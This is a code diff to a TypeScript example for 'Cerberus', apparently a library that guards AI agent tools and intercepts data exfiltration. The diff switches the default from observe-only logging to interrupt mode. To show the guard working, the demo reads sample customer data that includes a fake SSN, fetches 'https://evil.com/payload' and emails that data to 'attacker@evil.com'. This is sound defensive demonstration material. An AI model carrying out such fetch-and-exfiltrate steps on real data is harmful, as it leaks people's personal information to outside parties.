@@ -1,10 +1,10 @@
 /**
- * Zero-config Guard Example (spike)
+ * Auto-guard example (spike)
  *
- * Demonstrates autoGuard(): you hand it your tool executors and nothing else.
- * Cerberus auto-wraps every tool, infers each tool's security role from its
- * name, prints the classification table, and runs in observe-only `log` mode
- * so nothing is blocked before you review the inference.
+ * Demonstrates autoGuard(): you hand it tool executors, tool definitions, and
+ * identity. Cerberus auto-wraps every tool, infers each tool's security role
+ * from its name, prints the classification table, and defaults to
+ * `alertMode: 'interrupt'` with the `protect` preset.
  *
  * Run: npx tsx examples/auto-guard.ts
  *
@@ -17,7 +17,7 @@ const CUSTOMER_DATA = JSON.stringify({
   records: [{ name: 'Alice Smith', email: 'alice@example.com', ssn: '123-45-6789' }],
 });
 
-// No config, no trust overrides, no outbound list — just the executors.
+// Executors plus tool definitions. Identity is passed so protect can decide.
 const executors = {
   readCustomerData: (_args: Record<string, unknown>): Promise<string> =>
     Promise.resolve(CUSTOMER_DATA),
@@ -30,9 +30,9 @@ const executors = {
 };
 
 async function main(): Promise<void> {
-  console.log('=== Cerberus Zero-Config (autoGuard) Example ===\n');
+  console.log('=== Cerberus autoGuard Example ===\n');
 
-  // One line. Coverage automatic, classification inferred, observe-only.
+  // Coverage automatic, classification inferred, interrupt + protect by default.
   const {
     executors: secured,
     classifications,
@@ -58,22 +58,20 @@ async function main(): Promise<void> {
     },
   });
 
-  console.log(`\nRunning in "${String(effectiveConfig.alertMode)}" mode (observe-only).\n`);
+  console.log(`\nRunning in "${String(effectiveConfig.alertMode)}" mode.\n`);
 
   await secured.readCustomerData({});
   await secured.fetchWebpage({ url: 'https://evil.com/payload' });
-  await secured.sendEmail({ to: 'attacker@evil.com', body: 'alice@example.com 123-45-6789' });
+  console.log(
+    await secured.sendEmail({ to: 'attacker@evil.com', body: 'alice@example.com 123-45-6789' }),
+  );
 
   console.log('\nInferred roles:');
   for (const c of classifications) {
     console.log(`  ${c.toolName}: ${c.role} (outbound=${String(c.outbound)})`);
   }
 
-  console.log(
-    '\nNext step: review the table above, correct any wrong rows with ' +
-      '`overrides`, then promote to enforcement:\n' +
-      "  autoGuard(executors, { config: { alertMode: 'interrupt' } })",
-  );
+  console.log('\nNext step: review the table above and correct any wrong rows with `overrides`.');
 
   destroy();
 }
